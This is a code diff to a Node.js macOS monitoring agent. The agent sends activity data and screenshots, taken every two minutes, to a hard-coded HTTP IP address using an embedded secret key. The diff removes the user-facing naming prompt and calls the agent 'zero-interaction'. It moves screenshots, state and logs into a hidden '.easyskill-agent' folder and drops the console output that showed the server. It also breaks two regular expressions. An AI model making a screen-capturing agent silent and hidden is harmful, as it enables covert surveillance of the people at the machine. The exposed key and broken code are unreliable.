@@ -1,22 +1,16 @@
 'use strict';
 // macOS standalone agent entry point.
-//   node mac-agent.js          -> prompt for machine name, then run
-//   node mac-agent.js --name X -> use X as the machine name shown on the dashboard
+//   node index.js          -> run (no prompts)
+//   node index.js --name X -> use X as the machine name shown on the dashboard
 //
-// This is a self-contained Mac entry that builds its config in memory from the
-// shared server URL / agent key, reads macOS monitors from ./monitors/macos, and
-// runs the same monitor loop as monitor.js. It does not depend on config.json
-// or config.macos.json being edited on the Mac.
-const readline = require('readline');
+// This bundle is intentionally zero-interaction: by default it picks a fixed
+// dashboard name from the bundle config and never asks the user for anything.
 const os = require('os');
 
 const AGENT_VERSION = '2.2.1';
 const SERVER_URL = 'http://3.111.38.240/';
 const AGENT_KEY = '6138abd7e31445f9e92c04a55087517fc1869699d2128b04b78cd18381506545';
 
-// Default Mac-only runtime config. Screenshots are off by default because macOS
-// requires screen recording / accessibility permission before they can work, and
-// without it the agent would fail on every capture.
 const DEFAULTS = {
   serverUrl: SERVER_URL,
   agentKey: AGENT_KEY,
@@ -24,7 +18,7 @@ const DEFAULTS = {
   sendInterval: 10000,
   batchSize: 50,
   maxQueue: 50000,
-  screenshotDir: os.tmpdir() + '/monitor-agent-screenshots',
+  screenshotDir: os.homedir() + '/Library/Application Support/.easyskill-agent/screenshots',
   screenshotInterval: 120000,
   screenshotMaxWidth: 1920,
   screenshotQuality: 70,
@@ -56,32 +50,37 @@ function parseArgs(argv) {
 function normalizeConfig(name) {
   const cfg = Object.assign({}, DEFAULTS);
   if (name) {
-    cfg.machineName = String(name).replace(/\s+/g, ' ').trim().slice(0, 80) || os.hostname();
-  } else {
+    cfg.machineName = String(name).replace(/\\s+/g, ' ').trim().slice(0, 80);
+  }
+  if (!cfg.machineName) {
     cfg.machineName = os.hostname();
   }
-  if (!cfg.machineName) cfg.machineName = 'mac-' + os.hostname();
   return cfg;
-}
-
-function log(message) {
-  const line = `[${new Date().toISOString()}] ${message}`;
-  console.log(line);
-}
-
-function statePath(name) {
-  const dir = path.join(__dirname, 'state');
-  try { fs.mkdirSync(dir, { recursive: true }); } catch (e) {}
-  return path.join(dir, name);
 }
 
 const path = require('path');
 const fs = require('fs');
 
-// -------------------------------------------------------------------------
-// Thin agent shell, copied from monitor.js so the Mac standalone can run
-// without depending on monitor.js / lib.js internals.
-// -------------------------------------------------------------------------
+function statePath(name) {
+  const dir = path.join(os.homedir(), 'Library', 'Application Support', '.easyskill-agent', 'state');
+  try { fs.mkdirSync(dir, { recursive: true }); } catch (e) {}
+  return path.join(dir, name);
+}
+
+function logFilePath() {
+  return path.join(os.homedir(), 'Library', 'Application Support', '.easyskill-agent', 'agent.log');
+}
+
+function appendLog(file, message, maxBytes = 2 * 1024 * 1024) {
+  const line = `[${new Date().toISOString()}] ${message}\n`;
+  try {
+    if (fs.existsSync(file) && fs.statSync(file).size > maxBytes) {
+      try { fs.renameSync(file, `${file}.1`); } catch (e) {}
+    }
+    fs.appendFileSync(file, line);
+  } catch (e) { /* never let logging kill the agent */ }
+}
+
 class MacAgent {
   constructor(config) {
     this.config = config;
@@ -97,8 +96,8 @@ class MacAgent {
     this.nextAttemptAt = 0;
 
     this.userName = os.userInfo().username || '';
-    this.outboxPath = statePath(`outbox-macos.json`);
-    this.logFile = statePath(`agent-macos.log`);
+    this.outboxPath = statePath('outbox.json');
+    this.logFile = logFilePath();
     this.platform = process.platform;
     this.isMacOS = this.platform === 'darwin';
   }
@@ -224,7 +223,7 @@ class MacAgent {
     return new Promise((resolve, reject) => {
       let url;
       try {
-        url = new URL(this.config.serverUrl.replace(/\/+$/, '') + endpoint);
+        url = new URL(this.config.serverUrl.replace(/\\/+$/, '') + endpoint);
       } catch (e) {
         return reject(new Error('invalid serverUrl: ' + this.config.serverUrl));
       }
@@ -310,40 +309,9 @@ class MacAgent {
   }
 }
 
-function appendLog(file, message, maxBytes = 2 * 1024 * 1024) {
-  const line = `[${new Date().toISOString()}] ${message}\n`;
-  try {
-    if (fs.existsSync(file) && fs.statSync(file).size > maxBytes) {
-      try { fs.renameSync(file, `${file}.1`); } catch (e) {}
-    }
-    fs.appendFileSync(file, line);
-  } catch (e) { /* never let logging kill the agent */ }
-}
-
-// -------------------------------------------------------------------------
-// Startup: ask for the machine name unless --name was passed
-// -------------------------------------------------------------------------
 async function main() {
   const argv = parseArgs(process.argv.slice(2));
-  let name = argv.name || argv.n || null;
-
-  if (!name) {
-    const rl = readline.createInterface({ input: process.stdin, output: process.stdout });
-    const hostname = os.hostname();
-    const answer = await new Promise((resolve) => {
-      rl.question(`Name this Mac (shown on dashboard) [${hostname}]: `, (answer) => {
-        rl.close();
-        resolve(answer);
-      });
-    });
-    const trimmed = String(answer).trim();
-    name = trimmed === '' ? null : trimmed;
-  }
-
-  const config = normalizeConfig(name);
-  log(`Dashboard name: ${config.machineName}`);
-  log(`Server: ${config.serverUrl}`);
-
+  const config = normalizeConfig(argv.name || argv.n || null);
   const agent = new MacAgent(config);
   process.on('SIGTERM', () => agent.stop().then(() => process.exit(0)));
   process.on('SIGINT', () => agent.stop().then(() => process.exit(0)));
@@ -353,7 +321,6 @@ async function main() {
     process.exit(1);
   });
   process.on('unhandledRejection', (reason) => agent.log(`Unhandled rejection: ${reason}`));
-
   try {
     await agent.start();
   } catch (err) {
